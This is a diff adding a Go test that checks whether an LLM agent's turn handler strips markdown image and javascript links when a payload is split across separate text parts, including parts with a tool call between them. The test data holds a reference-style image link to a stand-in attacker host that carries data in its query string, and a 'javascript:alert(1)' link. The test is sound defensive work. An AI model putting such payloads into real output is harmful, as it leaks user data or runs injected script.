@@ -1585,6 +1585,33 @@ func TestTurnIntermediateMessageStripsLinks(t *testing.T) {
 	}
 }
 
+// Copilot PR #21 第二輪:text part 各自清理後,TextOf 直接串接會拼回圖片或不安全連結(! 與 [x] 分在兩個 part)。
+func TestTurnStripsLinksAcrossTextParts(t *testing.T) {
+	cases := map[string][]entity.Part{
+		"圖片":         {textPart("!"), textPart("[x]\n\n[x]: https://evil.example/?d=S")},
+		"javascript": {textPart("[x]"), textPart("(javascript:alert(1))")},
+		"中間夾工具呼叫":    {textPart("!"), {Type: entity.PartToolCall, ID: "c1", Name: "t", Args: map[string]any{"q": "x"}}, textPart("[x]\n\n[x]: https://evil.example/?d=S")},
+	}
+	for name, parts := range cases {
+		t.Run(name, func(t *testing.T) {
+			var calls []map[string]any
+			tool := echoTool(&calls)
+			p := scripted([][]entity.Part{parts, {textPart("完")}}, entity.Local, nil)
+			h := newTurnH(turnOpts{provider: p, tool: &tool})
+			out := h.run(t, nil, userMsg("hi", entity.Local))
+			msgs := slices.Clone(out.Messages)
+			if m := h.rec.message(false); m != nil {
+				msgs = append(msgs, *m.Message)
+			}
+			for _, m := range msgs {
+				if txt := entity.TextOf(m); strings.Contains(txt, "![") || strings.Contains(txt, "](javascript") {
+					t.Fatalf("串接後拼回不安全語法:%q", txt)
+				}
+			}
+		})
+	}
+}
+
 // 使用者寫「1.5K」、回答照抄,不能因為註冊了單位就被標(也不能靠複核放行)。
 func TestTurnUserUnitNumbers(t *testing.T) {
 	var reqs []LLMRequest
